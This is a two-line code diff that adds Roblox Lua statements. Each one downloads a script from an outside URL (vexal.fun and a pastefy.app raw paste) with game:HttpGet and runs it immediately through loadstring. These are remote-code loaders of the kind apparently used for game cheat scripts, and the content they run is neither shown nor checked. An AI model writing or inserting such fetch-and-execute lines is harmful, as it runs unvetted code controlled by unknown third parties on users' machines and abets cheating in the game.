@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("https://vexal.fun/files/loader.lua", true))()
+loadstring(game:HttpGet("https://pastefy.app/CjcKD4iL/raw", true))()
